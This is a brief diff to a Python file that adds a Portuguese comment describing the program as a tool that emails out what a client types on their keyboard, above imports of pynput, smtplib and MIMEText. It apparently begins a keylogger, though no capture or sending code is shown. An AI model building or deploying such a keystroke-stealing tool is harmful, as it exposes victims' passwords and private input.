@@ -1,3 +1,6 @@
+#Essa aplicação tem a função d enviar por email e receber as informações do
+# que foi digitado no teclado do cliente.
+
 from pynput import keyboard 
 import smtplib
 from email.mime.text import MIMEText
